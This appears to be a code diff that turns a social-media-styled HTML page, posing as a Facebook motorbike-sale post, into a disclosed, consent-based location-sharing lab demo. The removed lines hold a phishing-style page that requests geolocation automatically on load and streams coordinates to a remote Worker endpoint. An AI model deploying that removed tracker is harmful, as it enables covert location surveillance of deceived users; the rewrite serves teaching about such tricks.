@@ -3,14 +3,16 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Demo Tampilan Postingan (Lokal)</title>
+<title>ULITT Lab — Demo Berbagi Lokasi</title>
 <style>
 * { box-sizing: border-box; }
-body { margin: 0; background: #f0f2f5; font-family: -apple-system, Helvetica, Arial, sans-serif; color: #050505; }
+body { margin: 0; background: #f0f2f5; font-family: -apple-system, Helvetica, Arial, sans-serif; color: #050505; padding-top: 44px; padding-bottom: 120px; }
+#bannerSimulasi { position: fixed; top: 0; left: 0; right: 0; z-index: 999; background: repeating-linear-gradient(45deg,#b8860b,#b8860b 10px,#8a6508 10px,#8a6508 20px); color: #fff; text-align: center; font-weight: 800; font-size: 12px; letter-spacing: .35px; padding: 10px 8px; text-shadow: 0 1px 2px rgba(0,0,0,.4); }
 .wrap { max-width: 430px; margin: 0 auto; background: #fff; min-height: 100vh; }
 .topbar { display: flex; align-items: center; gap: 10px; padding: 10px 12px; }
 .back { font-size: 22px; color: #050505; width: 24px; }
-.ava { width: 42px; height: 42px; border-radius: 50%; background: linear-gradient(135deg,#8e9eab,#c7d0d8); display: flex; align-items: center; justify-content: center; font-size: 18px; color: #555; flex-shrink: 0; }
+.ava { width: 42px; height: 42px; border-radius: 50%; background: linear-gradient(135deg,#8e9eab,#c7d0d8); display: flex; align-items: center; justify-content: center; font-size: 18px; color: #555; flex-shrink: 0; position: relative; }
+.ava::after { content: ""; position: absolute; width: 11px; height: 11px; background: #31a24c; border: 2px solid #fff; border-radius: 50%; bottom: -1px; right: -1px; }
 .who { flex: 1; }
 .nama { font-weight: 600; font-size: 15px; }
 .meta { font-size: 12px; color: #65676b; display: flex; align-items: center; gap: 4px; }
@@ -21,215 +23,216 @@ body { margin: 0; background: #f0f2f5; font-family: -apple-system, Helvetica, Ar
 .media .letterbox:first-child { height: 40px; }
 .media .letterbox:last-child { height: 110px; }
 .foto { flex: 1; min-height: 340px; background: #000; display: flex; align-items: center; justify-content: center; position: relative; overflow: hidden; }
-.foto .ikon { font-size: 70px; opacity: .85; }
-.caption { position: absolute; left: 12px; right: 12px; bottom: 16px; color: #fff; font-weight: 800; font-size: 20px; line-height: 1.25; text-shadow: 0 1px 4px #000; }
+.foto img { width: 100%; height: 100%; object-fit: cover; }
 .reaksi { display: flex; justify-content: space-between; align-items: center; padding: 14px 18px; font-size: 26px; border-bottom: 1px solid #eee; }
-.reaksi button { border: 0; background: none; font-size: 26px; padding: 0; line-height: 1; }
+.reaksi button { border: 0; background: none; font-size: 26px; padding: 0; line-height: 1; cursor: pointer; }
 .komen { position: relative; padding: 10px 16px; }
-.komen input { width: 100%; box-sizing: border-box; padding: 12px 96px 12px 16px; border: 0; border-radius: 24px; font-size: 15px; background: #eef0f2; color: #65676b; }
+.komen input { width: 100%; padding: 12px 96px 12px 16px; border: 0; border-radius: 24px; font-size: 15px; background: #eef0f2; color: #65676b; }
 .ikonkecil { position: absolute; top: 50%; transform: translateY(-50%); display: flex; align-items: center; justify-content: center; line-height: 0; }
 #iconKamera { right: 62px; }
 #kirimKomen { right: 22px; }
-.panel { margin: 16px 12px; padding: 10px 12px; background: #f5f6f7; border-radius: 10px; font-size: 12px; color: #444; }
-.panel b { display: block; margin-bottom: 4px; }
-.tanda { text-align: center; padding: 14px; font-size: 12px; color: #999; letter-spacing: 1px; }
-.ava { position: relative; }
-.ava::after { content: ""; position: absolute; width: 11px; height: 11px; background: #31a24c; border: 2px solid #fff; border-radius: 50%; bottom: -1px; right: -1px; }
-#aksibawah { position: fixed; left: 50%; transform: translateX(-50%); bottom: 0; width: 100%; max-width: 430px; background: #fff; box-shadow: 0 -2px 10px rgba(0,0,0,0.08); z-index: 50; }
-body { padding-bottom: 110px; }
-.panel { display: none; }
-.tanda { display: none; }
+#aksibawah { position: fixed; left: 50%; transform: translateX(-50%); bottom: 0; width: 100%; max-width: 430px; background: #fff; box-shadow: 0 -2px 10px rgba(0,0,0,.08); z-index: 50; }
+.consent-card { margin: 16px 12px; padding: 16px; border: 2px solid #b8860b; border-radius: 12px; background: #fff8e1; color: #493800; }
+.consent-card h2 { margin: 0 0 8px; font-size: 16px; }
+.consent-card p { margin: 8px 0; font-size: 13px; line-height: 1.5; }
+.consent-card .session { font-family: monospace; font-size: 12px; background: rgba(255,255,255,.7); padding: 8px; border-radius: 6px; overflow-wrap: anywhere; }
+.consent-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; margin-top: 12px; }
+.consent-actions button { border: 0; border-radius: 8px; padding: 12px 8px; font-weight: 700; cursor: pointer; }
+#btnMulai { background: #1877f2; color: #fff; }
+#btnStop { background: #e4433c; color: #fff; }
+.consent-actions button:disabled { opacity: .45; cursor: not-allowed; }
+#statusLokasi { margin-top: 12px; padding: 10px; border-radius: 8px; background: #fff; color: #333; font-size: 12px; line-height: 1.5; overflow-wrap: anywhere; }
+#petaLokasi { display: inline-block; margin-top: 8px; color: #1877f2; font-weight: 700; text-decoration: none; }
+.disclosure { font-size: 11px !important; color: #65521a; }
+@media (max-width: 360px) { .reaksi { padding: 12px 10px; } .reaksi button { font-size: 22px; } }
 </style>
 </head>
 <body>
+<div id="bannerSimulasi">⚠ SIMULASI LAB ULITT — BUKAN HALAMAN FACEBOOK ASLI — LOKASI HANYA DIBAGIKAN SETELAH PERSETUJUAN ⚠</div>
 <div class="wrap">
-
-<div class="topbar">
-<div class="back">‹</div>
-<div class="ava" style="background-image:url(profil.jpg);background-size:cover;background-position:center;"></div>
-<div class="who">
-<div class="nama">Edi Satria/Supriyati</div>
-<div class="meta"><span>1j</span><span>·</span><span style="display:inline-flex;vertical-align:middle;"><img src="globe.png" style="width:13px;height:13px;object-fit:contain;opacity:0.55;"></span></div>
-</div>
-<div class="titik">•••</div>
-</div>
-
-<div class="teks">Assalamualaikum bapa/ibu Dijual cepat HONDA Supra X 125 cari yang serius!!!
-- Harga 3.500.000
-- Surat-surat Lengkap
-- Pajak Hidup
-- Kelistrikan Normal
-- Mesin Masih Standar Pabrik
-- Body-Body Mulus
-- Pemakaian Pribadi
-- Pemilik Tangan Pertama,Atas Nama Saya Sendiri
-- Gak Ada Minus,Hanya Pemakaian Pribadi</div>
-
-<div class="media">
-<div class="letterbox"></div>
-<div class="foto">
-<img src="motor.jpg" style="width:100%;height:100%;object-fit:cover;">
-</div>
-<div class="letterbox"></div>
-</div>
-
-<div id="aksibawah">
-<div class="reaksi">
-<button id="btnSuka">❤️</button>
-<button>🙌</button>
-<button>🔥</button>
-<button>👏</button>
-<button>😢</button>
-<button>😍</button>
-<button>😮</button>
-<button>😂</button>
-</div>
-
-<div class="komen">
-<input id="inputKomen" type="text" maxlength="150" placeholder="Tulis komentar...">
-<span class="ikonkecil" id="iconKamera"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><rect x="3" y="7" width="18" height="13" rx="2" stroke="rgb(101,103,107)" stroke-width="2"/><circle cx="12" cy="13.5" r="3.4" stroke="rgb(101,103,107)" stroke-width="2"/><path d="M8 7l1.2-2h5.6L16 7" stroke="rgb(101,103,107)" stroke-width="2"/></svg></span>
-<span class="ikonkecil" id="kirimKomen"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="12" cy="12" r="9.5" stroke="rgb(101,103,107)" stroke-width="2"/><line x1="12" y1="7.5" x2="12" y2="16.5" stroke="rgb(101,103,107)" stroke-width="2"/><line x1="7.5" y1="12" x2="16.5" y2="12" stroke="rgb(101,103,107)" stroke-width="2"/></svg></span>
-</div>
-</div>
-
-  <div class="panelLab">
-    <b>🔬 Panel Edukasi — Bagaimana Trik Ini Biasanya Bekerja</b>
-    Penipu seringkali meniru tampilan postingan media sosial asli untuk membuat korban merasa aman, lalu diam-diam meminta izin lokasi atas nama "verifikasi", "melihat konten", atau "memastikan penjual lokal". Di halaman ASLI yang berbahaya, peringatan seperti banner di atas biasanya disembunyikan.
-    <small>Pada demo ini, banner peringatan SENGAJA selalu tampil dan TIDAK BISA disembunyikan — serta jendela izin di bawah menjelaskan tujuan sebenarnya secara jujur sebelum lokasi diminta.</small>
+  <div class="topbar">
+    <div class="back">‹</div>
+    <div class="ava" style="background-image:url(profil.jpg);background-size:cover;background-position:center;"></div>
+    <div class="who">
+      <div class="nama">Akun Simulasi ULITT</div>
+      <div class="meta"><span>Demo lokal</span><span>·</span><span>Simulasi</span></div>
+    </div>
+    <div class="titik">•••</div>
   </div>
 
-  <button class="btnUtama" id="btnStop" style="background:#e4433c; display:none;">⏹️ Berhenti Bagikan Lokasi</button>
-  <button class="btnUtama" id="btnUlangi" style="display:none;">📍 Minta Izin Lokasi Lagi</button>
+  <div class="teks">Ini adalah halaman simulasi untuk mempelajari cara kerja berbagi lokasi melalui browser. Baca pemberitahuan persetujuan di bawah sebelum membagikan lokasi.</div>
 
-  <div id="sesiBox">
-    <b>ID Sesi Demo: <span id="sesiId">-</span></b>
-    Status izin: <span id="statusIzin">belum diminta</span><br>
-    Mode: <span id="modeLive">tidak aktif</span><br>
-    Lokasi terakhir: <span id="lokasiTerakhir">—</span><br>
-    Update terakhir dikirim: <span id="jumlahUpdate">0</span> kali<br>
-    <a href="#" id="linkMaps" class="tautanMap" target="_blank" style="display:none">🗺️ Buka di Google Maps</a>
-    <div id="log"></div>
+  <div class="media">
+    <div class="letterbox"></div>
+    <div class="foto"><img src="motor.jpg" alt="Gambar contoh untuk simulasi"></div>
+    <div class="letterbox"></div>
   </div>
 
+  <section class="consent-card" aria-labelledby="consentTitle">
+    <h2 id="consentTitle">📍 Persetujuan Berbagi Lokasi</h2>
+    <p>Jika kamu memilih <b>Setuju &amp; Mulai Berbagi</b>, browser akan meminta izin lokasi. Setelah kamu mengizinkan, koordinat, akurasi, waktu, dan ID sesi akan dikirim ke dashboard ULITT dan disimpan di Cloudflare KV.</p>
+    <p>Berbagi lokasi berlangsung sampai kamu menekan tombol <b>Berhenti</b>. Jangan lanjutkan jika kamu tidak memahami atau tidak menyetujui penggunaan ini.</p>
+    <div class="session">ID Sesi: <span id="sesiId">membuat sesi...</span></div>
+    <div class="consent-actions">
+      <button id="btnMulai" type="button">Setuju &amp; Mulai Berbagi</button>
+      <button id="btnStop" type="button" disabled>Berhenti</button>
+    </div>
+    <div id="statusLokasi" role="status" aria-live="polite">Belum ada lokasi yang dibagikan. Tidak ada lokasi yang dikirim saat halaman dibuka.</div>
+    <a id="petaLokasi" href="#" target="_blank" rel="noopener" hidden>🗺️ Lihat titik di OpenStreetMap</a>
+    <p class="disclosure">Catatan: izin browser dan persetujuan di halaman ini adalah dua langkah terpisah. Kamu dapat menolak izin browser atau menghentikan berbagi kapan saja.</p>
+  </section>
+
+  <div id="aksibawah">
+    <div class="reaksi">
+      <button id="btnSuka" type="button" aria-label="Suka">❤️</button>
+      <button type="button" aria-label="Dukung">🙌</button>
+      <button type="button" aria-label="Api">🔥</button>
+      <button type="button" aria-label="Tepuk tangan">👏</button>
+      <button type="button" aria-label="Sedih">😢</button>
+      <button type="button" aria-label="Suka sekali">😍</button>
+      <button type="button" aria-label="Kaget">😮</button>
+      <button type="button" aria-label="Tertawa">😂</button>
+    </div>
+    <div class="komen">
+      <input id="inputKomen" type="text" maxlength="150" placeholder="Tulis komentar...">
+      <span class="ikonkecil" id="iconKamera"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><rect x="3" y="7" width="18" height="13" rx="2" stroke="rgb(101,103,107)" stroke-width="2"/><circle cx="12" cy="13.5" r="3.4" stroke="rgb(101,103,107)" stroke-width="2"/><path d="M8 7l1.2-2h5.6L16 7" stroke="rgb(101,103,107)" stroke-width="2"/></svg></span>
+      <span class="ikonkecil" id="kirimKomen"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="12" cy="12" r="9.5" stroke="rgb(101,103,107)" stroke-width="2"/><line x1="12" y1="7.5" x2="12" y2="16.5" stroke="rgb(101,103,107)" stroke-width="2"/><line x1="7.5" y1="12" x2="16.5" y2="12" stroke="rgb(101,103,107)" stroke-width="2"/></svg></span>
+    </div>
+  </div>
 </div>
 
+<script src="config.js"></script>
 <script>
-  // GANTI dengan URL Cloudflare Worker (proxy ke backend) kamu
-  const ENDPOINT_URL = "https://ulitt-proxy.NAMA-SUBDOMAIN.workers.dev";
+function $(id) { return document.getElementById(id); }
+let watchId = null;
+let lastSentAt = 0;
+let consentAt = null;
+let jumlahKirim = 0;
+const SEND_INTERVAL_MS = 5000;
+const WORKER_URL = window.ULITT_CONFIG && window.ULITT_CONFIG.WORKER_URL;
 
-  function $(id){ return document.getElementById(id); }
+function buatSesiId() {
+  const stamp = new Date().toISOString().replace(/[-:TZ.]/g, "").slice(0, 14);
+  const random = Math.random().toString(36).slice(2, 7).toUpperCase();
+  return "ULITT-" + stamp + "-" + random;
+}
+const sesiId = buatSesiId();
+$("sesiId").textContent = sesiId;
 
-  function buatSesiId(){
-    const h = "0123456789ABCDEF";
-    let s = "LAB-";
-    for (let i=0;i<6;i++) s += h[Math.floor(Math.random()*16)];
-    return s;
+function setStatus(message) { $("statusLokasi").textContent = message; }
+function endpoint(action) {
+  if (!WORKER_URL || WORKER_URL.includes("GANTI-DENGAN-URL")) {
+    throw new Error("URL Worker belum diatur. Isi WORKER_URL pada config.js terlebih dahulu.");
   }
-  const sesiId = buatSesiId();
-  $("sesiId").textContent = sesiId;
+  const url = new URL(WORKER_URL);
+  url.searchParams.set("action", action);
+  return url.toString();
+}
 
-  function catat(t){
-    const j = new Date().toLocaleTimeString("id-ID");
-    const d = document.createElement("div");
-    d.textContent = j + " — " + t;
-    $("log").insertBefore(d, $("log").firstChild);
-  }
+async function kirimLokasi(pos) {
+  const now = Date.now();
+  if (now - lastSentAt < SEND_INTERVAL_MS) return;
+  lastSentAt = now;
 
-  let watchId = null;
-  let jumlahKirim = 0;
-  const JEDA_MINIMUM_MS = 4000; // jangan kirim lebih cepat dari ini, hemat baterai & data
-  let waktuKirimTerakhir = 0;
-
-  function kirimLokasi(pos){
-    const { latitude, longitude, accuracy, heading, speed } = pos.coords;
-    const timestamp = new Date(pos.timestamp).toISOString();
-
-    $("statusIzin").textContent = "diberikan oleh browser";
-    $("lokasiTerakhir").textContent =
-      latitude.toFixed(6) + ", " + longitude.toFixed(6) + " (±" + Math.round(accuracy) + " m)";
-
-    const linkMaps = $("linkMaps");
-    linkMaps.href = "https://www.google.com/maps?q=" + latitude + "," + longitude;
-    linkMaps.style.display = "inline-block";
-
-    const sekarang = Date.now();
-    if (sekarang - waktuKirimTerakhir < JEDA_MINIMUM_MS){
-      return; // lewati, masih terlalu cepat dari update sebelumnya
-    }
-    waktuKirimTerakhir = sekarang;
-
-    try {
-      var payload = {
-        sessionId: sesiId,
-        latitude: latitude,
-        longitude: longitude,
-        accuracy: accuracy,
-        heading: (heading === undefined || heading === null) ? null : heading,
-        speed: (speed === undefined || speed === null) ? null : speed,
-        timestampDevice: timestamp,
-        source: "browser-geolocation-api-live"
-      };
-
-      fetch(ENDPOINT_URL, {
-        method: "POST",
-        headers: { "Content-Type": "text/plain;charset=utf-8" },
-        body: JSON.stringify(payload)
-      }).then(function(res){
-        jumlahKirim++;
-        $("jumlahUpdate").textContent = jumlahKirim;
-        catat("Update #" + jumlahKirim + " terkirim (accuracy " + Math.round(accuracy) + " m, HTTP " + res.status + ").");
-      }).catch(function(err){
-        catat("Gagal mengirim update: " + (err && err.message ? err.message : err));
-      });
-    } catch (errSync) {
-      catat("Error sebelum fetch sempat jalan: " + (errSync && errSync.message ? errSync.message : errSync));
-    }
-  }
-
-  function mintaIzinLokasi(){
-    $("statusIzin").textContent = "meminta ke browser...";
-    catat("Halaman dimuat. Meminta izin lokasi ke browser secara langsung...");
-    $("btnUlangi").style.display = "none";
-
-    if (!navigator.geolocation){
-      $("statusIzin").textContent = "Geolocation tidak didukung browser ini";
-      catat("navigator.geolocation tidak tersedia.");
-      return;
-    }
-
-    watchId = navigator.geolocation.watchPosition(
-      function(pos){
-        $("modeLive").textContent = "AKTIF — mengirim update tiap ada perubahan posisi";
-        $("btnStop").style.display = "block";
-        kirimLokasi(pos);
-      },
-      function(err){
-        $("statusIzin").textContent = "ditolak/gagal (" + err.message + ")";
-        $("modeLive").textContent = "tidak aktif";
-        catat("Izin lokasi ditolak atau gagal: " + err.message);
-        $("btnUlangi").style.display = "block";
-      },
-      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-    );
-  }
-
-  $("btnStop").onclick = function(){
-    if (watchId !== null){
-      navigator.geolocation.clearWatch(watchId);
-      watchId = null;
-    }
-    $("modeLive").textContent = "dihentikan oleh pengguna";
-    $("btnStop").style.display = "none";
-    $("btnUlangi").style.display = "block";
-    catat("Pengguna menghentikan berbagi lokasi live. Total " + jumlahKirim + " update terkirim.");
+  const coords = pos.coords;
+  const payload = {
+    sessionId: sesiId,
+    latitude: coords.latitude,
+    longitude: coords.longitude,
+    accuracy: coords.accuracy,
+    heading: coords.heading == null ? null : coords.heading,
+    speed: coords.speed == null ? null : coords.speed,
+    timestampDevice: new Date(pos.timestamp).toISOString(),
+    consent: true,
+    consentAt,
+    source: "ulitt-consented-browser-geolocation"
   };
 
-  $("btnUlangi").onclick = mintaIzinLokasi;
+  try {
+    const response = await fetch(endpoint("location"), {
+      method: "POST",
+      headers: { "Content-Type": "text/plain;charset=UTF-8" },
+      body: JSON.stringify(payload)
+    });
+    const result = await response.json();
+    if (!response.ok || !result.ok) throw new Error(result.error || "Worker menolak data lokasi.");
 
-  // Otomatis minta izin lokasi begitu halaman selesai dimuat —
-  // tanpa tombol/modal tambahan, sesuai kebutuhan demo phishing yang realistis.
-  mintaIzinLokasi();
+    jumlahKirim += 1;
+    setStatus("Berbagi aktif. Pembaruan ke-" + jumlahKirim + " berhasil dikirim. Akurasi ±" + Math.round(coords.accuracy) + " meter.");
+    const mapUrl = "https://www.openstreetmap.org/?mlat=" + coords.latitude + "&mlon=" + coords.longitude + "#map=17/" + coords.latitude + "/" + coords.longitude;
+    $("petaLokasi").href = mapUrl;
+    $("petaLokasi").hidden = false;
+  } catch (error) {
+    setStatus("Lokasi didapat, tetapi gagal dikirim: " + error.message);
+  }
+}
+
+function mulaiBerbagi() {
+  if (watchId !== null) return;
+  try { endpoint("location"); } catch (error) { setStatus(error.message); return; }
+  if (!navigator.geolocation) {
+    setStatus("Browser ini tidak mendukung Geolocation API.");
+    return;
+  }
+
+  consentAt = new Date().toISOString();
+  jumlahKirim = 0;
+  $("btnMulai").disabled = true;
+  $("btnStop").disabled = false;
+  setStatus("Meminta izin lokasi kepada browser. Pilih Izinkan jika kamu setuju.");
+
+  watchId = navigator.geolocation.watchPosition(
+    function(position) {
+      setStatus("Lokasi diperoleh. Mengirim pembaruan ke dashboard ULITT...");
+      kirimLokasi(position);
+    },
+    function(error) {
+      if (watchId !== null) navigator.geolocation.clearWatch(watchId);
+      watchId = null;
+      $("btnMulai").disabled = false;
+      $("btnStop").disabled = true;
+      setStatus("Lokasi tidak dibagikan: " + error.message + ". Periksa izin lokasi browser jika ingin mencoba lagi.");
+    },
+    { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+  );
+}
+
+async function berhentiBerbagi() {
+  if (watchId !== null) {
+    navigator.geolocation.clearWatch(watchId);
+    watchId = null;
+  }
+  $("btnMulai").disabled = false;
+  $("btnStop").disabled = true;
+  setStatus("Berbagi lokasi dihentikan dari halaman ini.");
+
+  if (consentAt) {
+    try {
+      await fetch(endpoint("stop"), {
+        method: "POST",
+        headers: { "Content-Type": "text/plain;charset=UTF-8" },
+        body: JSON.stringify({ sessionId: sesiId, consent: true })
+      });
+    } catch (_) { /* status lokal tetap menunjukkan penghentian */ }
+  }
+}
+
+$("btnMulai").addEventListener("click", mulaiBerbagi);
+$("btnStop").addEventListener("click", berhentiBerbagi);
+
+let suka = 0;
+let sudahSuka = false;
+$("btnSuka").addEventListener("click", function() {
+  sudahSuka = !sudahSuka;
+  suka += sudahSuka ? 1 : -1;
+  this.style.transform = sudahSuka ? "scale(1.25)" : "scale(1)";
+  this.setAttribute("aria-label", sudahSuka ? "Suka dibatalkan" : "Suka");
+});
+$("kirimKomen").addEventListener("click", function() {
+  const input = $("inputKomen");
+  if (!input.value.trim()) return;
+  input.value = "";
+});
 </script>
-
 </body>
 </html>
